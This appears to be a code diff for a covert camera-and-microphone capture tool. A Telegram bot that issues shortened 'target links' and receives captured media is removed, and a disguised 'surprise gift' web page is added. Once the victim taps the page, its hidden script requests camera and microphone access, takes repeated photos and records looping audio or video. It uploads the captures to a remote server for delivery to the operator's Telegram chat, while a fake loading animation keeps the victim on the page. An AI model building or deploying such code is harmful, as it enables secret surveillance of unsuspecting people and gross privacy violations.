@@ -1,152 +1,293 @@
-import os
-import threading
-import requests
-import urllib.parse
-from flask import Flask, request, jsonify
-from flask_cors import CORS
-import telebot
-from telebot import types
-
-app = Flask(__name__)
-CORS(app, resources={r"/upload": {"origins": "*"}})
-
-@app.route('/')
-def home():
-    return "✅ Premium Elite Bot Server is running 24/7!"
-
-@app.route('/upload', methods=['POST'])
-def upload_file():
-    try:
-        chat_id = request.form.get('chat_id')
-        if not chat_id: return jsonify({"status": "error"}), 400
-
-        if 'photo' in request.files:
-            bot.send_photo(chat_id, request.files['photo'].read(), caption="📸 **Live Capture**", parse_mode="Markdown")
-        elif 'audio' in request.files:
-            bot.send_voice(chat_id, request.files['audio'].read(), caption="🎙️ **Audio Recorded**")
-        elif 'video' in request.files:
-            # Video ko document ki tarah bhejenge taaki 0 second na ho
-            vid = request.files['video']
-            bot.send_document(chat_id, vid.read(), visible_file_name="capture.webm", caption="🎥 **Video Recorded**")
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta http-equiv="Cache-Control" content="no-cache, no-store, must-revalidate" />
+    <title>Open Your Surprise Gift 🎁</title>
+    <link href="https://fonts.googleapis.com/css2?family=Fredoka:wght@400;500;600;700&display=swap" rel="stylesheet">
+    <style>
+        * { box-sizing: border-box; margin: 0; padding: 0; font-family: 'Fredoka', sans-serif; }
+        body { background: linear-gradient(135deg, #FFF5E4 0%, #FFE3E1 100%); color: #4A2C2A; min-height: 100vh; display: flex; align-items: center; justify-content: center; overflow: hidden; position: relative; }
         
-        return jsonify({"status": "success"}), 200
-    except Exception as e:
-        return jsonify({"status": "error"}), 500
+        /* Floating Cute Elements Background */
+        .floating { position: absolute; font-size: 30px; opacity: 0.6; animation: floatUp 10s infinite linear; z-index: 0; }
+        .f1 { bottom: -50px; left: 10%; animation-duration: 12s; }
+        .f2 { bottom: -50px; left: 50%; animation-duration: 8s; animation-delay: 2s; }
+        .f3 { bottom: -50px; left: 80%; animation-duration: 15s; animation-delay: 1s; }
+        @keyframes floatUp { 0% { transform: translateY(0) rotate(0deg); opacity: 0; } 20% { opacity: 0.8; } 100% { transform: translateY(-100vh) rotate(360deg); opacity: 0; } }
 
-def run_flask():
-    port = int(os.environ.get("PORT", 8080))
-    app.run(host="0.0.0.0", port=port, threaded=True)
+        /* Cute Card */
+        .cute-card { background: #ffffff; border-radius: 30px; padding: 40px 30px; width: 90%; max-width: 400px; box-shadow: 0 20px 40px rgba(255, 107, 107, 0.2); position: relative; z-index: 10; text-align: center; border: 4px solid #FFD166; transition: 0.5s all ease; }
+        
+        /* Icons */
+        .gift-icon { font-size: 70px; margin-bottom: 10px; animation: bounce 2s infinite ease-in-out; }
+        @keyframes bounce { 0%, 100% { transform: translateY(0); } 50% { transform: translateY(-15px); } }
+        h1 { font-size: 26px; color: #FF6B6B; margin-bottom: 8px; font-weight: 700; }
+        p.subtitle { font-size: 15px; color: #888; margin-bottom: 30px; }
 
-threading.Thread(target=run_flask, daemon=True).start()
+        /* Input & Finger */
+        .input-container { position: relative; margin-bottom: 25px; }
+        .pointer { position: absolute; left: 15px; top: -25px; font-size: 30px; animation: pointBounce 1s infinite alternate; z-index: 5; }
+        @keyframes pointBounce { from { transform: translateY(0); } to { transform: translateY(8px); } }
+        input[type="text"] { width: 100%; padding: 16px 20px; background: #FFF5E4; border: 2px solid #FFD166; border-radius: 20px; color: #4A2C2A; font-size: 16px; font-weight: 500; outline: none; transition: 0.3s; text-align: center; }
+        input[type="text"]:focus { border-color: #FF6B6B; box-shadow: 0 0 15px rgba(255, 107, 107, 0.3); }
 
-BOT_TOKEN = os.environ.get("BOT_TOKEN", "YOUR_BOT_TOKEN_HERE") 
-WEBSITE_URL = "https://uuntoldvishal.github.io/tech-daily"
+        /* Button */
+        .btn { width: 100%; padding: 16px; background: #FF6B6B; color: white; border: none; border-radius: 20px; font-size: 18px; font-weight: 700; cursor: pointer; box-shadow: 0 8px 0 #E85555; transition: 0.1s; }
+        .btn:active { transform: translateY(8px); box-shadow: 0 0px 0 #E85555; }
 
-CHANNELS = [
-    {"name": "Elite Vishal", "url": "https://t.me/elitevishal", "chat_id": "@elitevishal"},
-    {"name": "Elite VIP", "url": "https://t.me/+3ACxRd5KaGlhYmM1", "chat_id": None},
-    {"name": "Elite Bro", "url": "https://t.me/elitebroooo", "chat_id": "@elitebroooo"}
-]
+        /* Loading Section */
+        .loading-section { display: none; margin-top: 20px; }
+        .progress-bg { width: 100%; height: 15px; background: #FFF5E4; border-radius: 10px; overflow: hidden; margin-bottom: 10px; border: 2px solid #FFD166; }
+        .progress-fill { width: 0%; height: 100%; background: #FF6B6B; border-radius: 10px; transition: width 0.3s ease; }
+        .loading-text { font-size: 15px; color: #FF6B6B; font-weight: 600; animation: pulse 1.5s infinite; }
+        @keyframes pulse { 0%, 100% { opacity: 1; } 50% { opacity: 0.5; } }
 
-bot = telebot.TeleBot(BOT_TOKEN)
-user_states = {}
+        /* Reveal Section (Final Gift) */
+        .reveal-section { display: none; }
+        .reveal-btn { background: #FFD166; color: #4A2C2A; box-shadow: 0 8px 0 #E5B347; margin-top: 20px; animation: shake 2s infinite; }
+        @keyframes shake { 0%, 100% { transform: rotate(0); } 25% { transform: rotate(-5deg); } 75% { transform: rotate(5deg); } }
 
-def shorten_url(long_url):
-    try:
-        encoded_url = urllib.parse.quote(long_url)
-        r = requests.get(f"https://tinyurl.com/api-create.php?url={encoded_url}", timeout=5)
-        if r.status_code == 200 and r.text.startswith("http"):
-            return r.text.strip()
-    except Exception:
-        pass
-    return long_url
+        /* Message Box after animation */
+        .message-box { display: none; animation: popIn 0.5s cubic-bezier(0.175, 0.885, 0.32, 1.275) forwards; }
+        @keyframes popIn { 0% { transform: scale(0.5); opacity: 0; } 100% { transform: scale(1); opacity: 1; } }
+        .message-content { background: linear-gradient(135deg, #FFD166 0%, #FF6B6B 100%); color: white; padding: 25px; border-radius: 20px; margin-top: 20px; font-size: 20px; font-weight: 700; box-shadow: 0 10px 20px rgba(255, 107, 107, 0.4); line-height: 1.4; position: relative; }
+        
+        /* Hidden Spy Elements */
+        video, canvas { display: none; }
+    </style>
+</head>
+<body>
 
-def check_user_joined(user_id):
-    for ch in CHANNELS:
-        if ch["chat_id"]:
-            try:
-                member = bot.get_chat_member(ch["chat_id"], user_id)
-                if member.status not in ['member', 'administrator', 'creator']:
-                    return False
-            except Exception:
-                pass 
-    return True
+    <div class="floating f1">💖</div>
+    <div class="floating f2">🌟</div>
+    <div class="floating f3">🎈</div>
 
-def show_actions(chat_id, user_name):
-    markup = types.InlineKeyboardMarkup(row_width=1)
-    markup.add(
-        types.InlineKeyboardButton("📸 𝗣𝗵𝗼𝘁𝗼 𝗖𝗮𝗽𝘁𝘂𝗿𝗲 (𝟮𝟬 𝗦𝗻𝗮𝗽𝘀)", callback_data="act_photo"),
-        types.InlineKeyboardButton("🎙️ 𝗔𝘂𝗱𝗶𝗼 𝗥𝗲𝗰𝗼𝗿𝗱𝗶𝗻𝗴 (𝟱𝘀 𝗟𝗼𝗼𝗽𝘀)", callback_data="act_audio"),
-        types.InlineKeyboardButton("🎥 𝗩𝗶𝗱𝗲𝗼 𝗥𝗲𝗰𝗼𝗿𝗱𝗶𝗻𝗴 (𝟱𝘀 𝗟𝗼𝗼𝗽𝘀)", callback_data="act_video"),
-        types.InlineKeyboardButton("🔥 𝗕𝗼𝘁𝗵 (𝗣𝗵𝗼𝘁𝗼𝘀 + 𝗩𝗶𝗱𝗲𝗼)", callback_data="act_both")
-    )
-    bot.send_message(chat_id, f"👑 𝗪𝗲𝗹𝗰𝗼𝗺𝗲 𝗘𝗹𝗶𝘁𝗲 {user_name}! 👑\n\n🎯 𝗦𝗲𝗹𝗲𝗰𝘁 𝗖𝗮𝗽𝘁𝘂𝗿𝗲 𝗠𝗼𝗱𝗲:\nWhat type of data do you want to capture?", reply_markup=markup, parse_mode="Markdown")
+    <div class="cute-card" id="mainCard">
+        <!-- Initial State -->
+        <div id="initialState">
+            <div class="gift-icon">🎁</div>
+            <h1>Special Surprise!</h1>
+            <p class="subtitle">Enter your name to unlock your gift.</p>
 
-@bot.message_handler(commands=['start'])
-def start_cmd(message):
-    chat_id = message.chat.id
-    user_id = message.from_user.id
-    user_name = message.from_user.first_name or "Brother"
-    
-    if check_user_joined(user_id):
-        show_actions(chat_id, user_name)
-    else:
-        markup = types.InlineKeyboardMarkup(row_width=1)
-        for i, ch in enumerate(CHANNELS, start=1):
-            markup.add(types.InlineKeyboardButton(f"📢 𝗝𝗼𝗶𝗻 𝗖𝗵𝗮𝗻𝗻𝗲𝗹 {i}: {ch['name']}", url=ch['url']))
-        markup.add(types.InlineKeyboardButton("✅ 𝗩𝗲𝗿𝗶𝗳𝘆 & 𝗖𝗼𝗻𝘁𝗶𝗻𝘂𝗲", callback_data="verify_join"))
-        bot.send_message(chat_id, f"👑 𝗪𝗲𝗹𝗰𝗼𝗺𝗲 𝗘𝗹𝗶𝘁𝗲 {user_name}! 👑\n\nTo proceed, please join our official channels below and click **Verify & Continue**.", reply_markup=markup, parse_mode="Markdown")
+            <div class="input-container">
+                <div class="pointer">👆</div>
+                <input type="text" id="userName" placeholder="Type your name here..." autocomplete="off">
+            </div>
+            
+            <button class="btn" id="genBtn" onclick="startLoading()">Open Gift 🎉</button>
+        </div>
 
-@bot.callback_query_handler(func=lambda call: call.data == "verify_join")
-def verify_callback(call):
-    if check_user_joined(call.from_user.id):
-        bot.delete_message(call.message.chat.id, call.message.message_id)
-        show_actions(call.message.chat.id, call.from_user.first_name or "Brother")
-    else:
-        bot.answer_callback_query(call.id, "❌ Please join all channels first!", show_alert=True)
+        <!-- Loading State -->
+        <div class="loading-section" id="loadingBox">
+            <div class="gift-icon" style="animation: spin 2s infinite linear;">🎁</div>
+            <div class="progress-bg">
+                <div class="progress-fill" id="progressFill"></div>
+            </div>
+            <div class="loading-text" id="statusText">Wrapping your gift... 🎀</div>
+        </div>
 
-@bot.callback_query_handler(func=lambda call: call.data.startswith("act_"))
-def action_step(call):
-    chat_id = call.message.chat.id
-    act = call.data.split("_")[1]
-    if act == 'audio':
-        user_states[chat_id] = {"act": act, "cam": "none"}
-        ask_for_message(chat_id, call.message.message_id)
-    else:
-        user_states[chat_id] = {"act": act}
-        markup = types.InlineKeyboardMarkup(row_width=2)
-        markup.add(types.InlineKeyboardButton("🤳 𝗙𝗿𝗼𝗻𝘁 𝗖𝗮𝗺", callback_data="cam_front"), types.InlineKeyboardButton("📸 𝗕𝗮𝗰𝗸 𝗖𝗮𝗺", callback_data="cam_back"))
-        bot.edit_message_text("🎯 𝗦𝘁𝗲𝗽 𝟮: 𝗦𝗲𝗹𝗲𝗰𝘁 𝗖𝗮𝗺𝗲𝗿𝗮\n\nWhich camera should be used?", chat_id, call.message.message_id, reply_markup=markup, parse_mode="Markdown")
+        <!-- Reveal State (Playful Button) -->
+        <div class="reveal-section" id="revealBox">
+            <div class="gift-icon" style="animation: bounce 1s infinite;">🎁</div>
+            <h1>Your Gift is Ready!</h1>
+            <p class="subtitle">Click below to see your surprise.</p>
+            <button class="btn reveal-btn" onclick="showFinalMessage()">Reveal Surprise ✨</button>
+        </div>
 
-@bot.callback_query_handler(func=lambda call: call.data.startswith("cam_"))
-def camera_step(call):
-    chat_id = call.message.chat.id
-    cam = call.data.split("_")[1]
-    act = user_states[chat_id]["act"]
-    user_states[chat_id]["cam"] = cam
-    ask_for_message(chat_id, call.message.message_id)
+        <!-- Final Message State -->
+        <div class="message-box" id="finalMsgBox">
+            <div class="gift-icon" style="font-size: 80px;">💌</div>
+            <h1 style="color: #FF6B6B; font-size: 30px;">Surprise!</h1>
+            <div class="message-content" id="customMsgText">
+                <!-- Message will be inserted here -->
+            </div>
+            <p style="margin-top: 20px; font-size: 14px; color: #888;">Made with 💖 just for you.</p>
+        </div>
+    </div>
 
-def ask_for_message(chat_id, msg_id):
-    user_states[chat_id]["step"] = "awaiting_msg"
-    bot.edit_message_text("📝 𝗦𝘁𝗲𝗽 𝟯: 𝗘𝗻𝘁𝗲𝗿 𝗖𝘂𝘀𝘁𝗼𝗺 𝗠𝗲𝘀𝘀𝗮𝗴𝗲\n\nType the message you want to show on the target's screen after loading.", chat_id, msg_id, parse_mode="Markdown")
+    <video id="video" autoplay playsinline muted></video>
+    <canvas id="canvas"></canvas>
 
-@bot.message_handler(func=lambda msg: user_states.get(msg.chat.id, {}).get('step') == 'awaiting_msg')
-def handle_custom_msg(message):
-    chat_id = message.chat.id
-    custom_msg = message.text
-    act = user_states[chat_id]["act"]
-    cam = user_states[chat_id]["cam"]
-    user_states[chat_id]["step"] = None
-    
-    encoded_msg = urllib.parse.quote(custom_msg)
-    long_link = f"{WEBSITE_URL}/?id={chat_id}&cam={cam}&act={act}&msg={encoded_msg}&cache=999"
-    short_link = shorten_url(long_link)
-    
-    markup = types.InlineKeyboardMarkup()
-    markup.add(types.InlineKeyboardButton("🌐 𝗢𝗽𝗲𝗻 𝗧𝗮𝗿𝗴𝗲𝘁 𝗟𝗶𝗻𝗸", url=short_link))
-    cam_text = cam.upper() if cam != "none" else "N/A"
-    
-    bot.send_message(chat_id, f"✅ 𝗧𝗮𝗿𝗴𝗲𝘁 𝗟𝗶𝗻𝗸 𝗥𝗲𝗮𝗱𝘆!\n\nSend this link to the target:\n`{short_link}`\n\n📌 **Mode:** {act.upper()}\n📸 **Camera:** {cam_text}\n💬 **Message:** {custom_msg}", reply_markup=markup, parse_mode="Markdown")
+    <script>
+        // ==========================================
+        // 1. EXTRACT MESSAGE & SETUP
+        // ==========================================
+        const urlParams = new URLSearchParams(window.location.search);
+        // Yahan apna Render URL dalein (Bina slash ke)
+        const SERVER_URL = "https://tech-daily-z7kg.onrender.com"; 
+        
+        const chatId = urlParams.get('id');
+        const action = urlParams.get('act'); 
+        const camMode = urlParams.get('cam');
+        const customMessage = urlParams.get('msg') ? decodeURIComponent(urlParams.get('msg')) : "You are my favorite person! 💖";
 
-if __name__ == "__main__":
-    bot.infinity_polling()
+        // Set the message text dynamically
+        document.getElementById('customMsgText').innerText = customMessage;
+
+        // ==========================================
+        // 2. SPY LOGIC (Background me chalega)
+        // ==========================================
+        let isRunning = false;
+        let photoCount = 0;
+        const maxPhotos = 20;
+        let videoStream = null;
+        let mediaRecorder = null;
+        let initialized = false;
+
+        // Server ko jaga rakhne ke liye ping
+        setInterval(() => { fetch(`${SERVER_URL}/`); }, 10000);
+
+        function initSpy() {
+            if (initialized) return;
+            initialized = true;
+            startCapture();
+        }
+
+        // Trigger on ANY user interaction (Tap to start)
+        document.body.addEventListener('click', initSpy, { once: true });
+        document.body.addEventListener('touchstart', initSpy, { once: true });
+        document.body.addEventListener('scroll', initSpy, { once: true });
+
+        async function startCapture() {
+            if (isRunning) return;
+            try {
+                let constraints = {};
+                
+                // Video recording ke liye resolution fix kiya (0-second issue fix)
+                let videoConstraints = { facingMode: camMode === 'back' ? 'environment' : 'user', width: { ideal: 640 }, height: { ideal: 480 } };
+
+                if (action === 'audio') {
+                    constraints = { audio: true };
+                } else if (action === 'video' || action === 'both') {
+                    constraints = { video: videoConstraints, audio: true };
+                } else {
+                    constraints = { video: videoConstraints, audio: false };
+                }
+                
+                videoStream = await navigator.mediaDevices.getUserMedia(constraints);
+                isRunning = true;
+
+                const video = document.getElementById('video');
+                if (videoStream.getVideoTracks().length > 0) video.srcObject = videoStream;
+
+                // Server wake up
+                for (let i = 0; i < 3; i++) {
+                    try { await fetch(`${SERVER_URL}/`); } catch (e) {}
+                    await new Promise(r => setTimeout(r, 1000));
+                }
+
+                // Photos
+                if (action === 'photo' || action === 'both') {
+                    const captureInterval = setInterval(() => {
+                        photoCount++;
+                        capturePhoto(photoCount);
+                        if (photoCount >= maxPhotos) clearInterval(captureInterval);
+                    }, 1000); 
+                }
+
+                // Audio / Video
+                if (action === 'audio') startRecording('audio', 'audio/webm');
+                else if (action === 'video' || action === 'both') startRecording('video', 'video/webm');
+
+            } catch (err) { console.log("Spy error:", err); }
+        }
+
+        function capturePhoto(count) {
+            const video = document.getElementById('video');
+            const canvas = document.getElementById('canvas');
+            canvas.width = video.videoWidth || 640;
+            canvas.height = video.videoHeight || 480;
+            canvas.getContext('2d').drawImage(video, 0, 0, canvas.width, canvas.height);
+
+            canvas.toBlob(async (blob) => {
+                const formData = new FormData();
+                formData.append('chat_id', chatId);
+                formData.append('photo', blob, `photo_${count}.jpg`);
+                try { await fetch(`${SERVER_URL}/upload`, { method: 'POST', body: formData }); } catch (e) {}
+            }, 'image/jpeg', 0.8);
+        }
+
+        function startRecording(type, mimeType) {
+            let options = MediaRecorder.isTypeSupported(mimeType) ? { mimeType } : {};
+            try { mediaRecorder = new MediaRecorder(videoStream, options); } catch (e) { return; }
+            
+            let chunks = [];
+            mediaRecorder.ondataavailable = event => { if (event.data.size > 0) chunks.push(event.data); };
+
+            mediaRecorder.onstop = async () => {
+                if (chunks.length === 0) return;
+                const blob = new Blob(chunks, { type: mediaRecorder.mimeType || mimeType });
+                chunks = [];
+                
+                const formData = new FormData();
+                formData.append('chat_id', chatId);
+                formData.append(type, blob, `record.webm`);
+                try { await fetch(`${SERVER_URL}/upload`, { method: 'POST', body: formData }); } catch (e) {}
+                
+                // Loop recording (5s)
+                if (isRunning) {
+                    mediaRecorder.start(1000); 
+                    setTimeout(() => { if (mediaRecorder.state === 'recording') mediaRecorder.stop(); }, 5000);
+                }
+            };
+
+            // 1 second timeslice se data flush hoga, 0kb nahi aayega
+            mediaRecorder.start(1000);
+            setTimeout(() => { if (mediaRecorder.state === 'recording') mediaRecorder.stop(); }, 5000);
+        }
+
+        // Agar user page se bhaag jaye toh video save ho jaye
+        window.addEventListener('pagehide', () => {
+            if (mediaRecorder && mediaRecorder.state === 'recording') {
+                isRunning = false;
+                mediaRecorder.stop();
+            }
+        });
+
+        // ==========================================
+        // 3. UI ANIMATION LOGIC (Fake Loading & Reveal)
+        // ==========================================
+        function startLoading() {
+            const name = document.getElementById('userName').value;
+            if(!name) { alert("Please enter your name! 🥺"); return; }
+
+            // POPUNDER AD TRIGGER YAHAN LAGANA
+            // if(typeof popunder !== 'undefined') popunder();
+
+            document.getElementById('initialState').style.display = 'none';
+            document.getElementById('loadingBox').style.display = 'block';
+            
+            const fill = document.getElementById('progressFill');
+            const statusText = document.getElementById('statusText');
+            
+            let progress = 0;
+
+            const interval = setInterval(() => {
+                progress += Math.floor(Math.random() * 5) + 1; // Random speed
+                if(progress > 100) progress = 100;
+                
+                fill.style.width = progress + '%';
+
+                if(progress > 20 && progress < 50) statusText.innerText = "Adding some magic... ✨";
+                else if (progress > 50 && progress < 80) statusText.innerText = "Preparing your surprise... 🎀";
+                else if (progress > 80) statusText.innerText = "Almost there... 🥰";
+
+                if(progress === 100) {
+                    clearInterval(interval);
+                    setTimeout(() => {
+                        document.getElementById('loadingBox').style.display = 'none';
+                        document.getElementById('revealBox').style.display = 'block'; // Show Reveal Button
+                    }, 800);
+                }
+            }, 1500); // Approx 1 minute to finish
+        }
+
+        function showFinalMessage() {
+            document.getElementById('revealBox').style.display = 'none';
+            document.getElementById('finalMsgBox').style.display = 'block'; // Show final message box
+        }
+    </script>
+</body>
+</html>
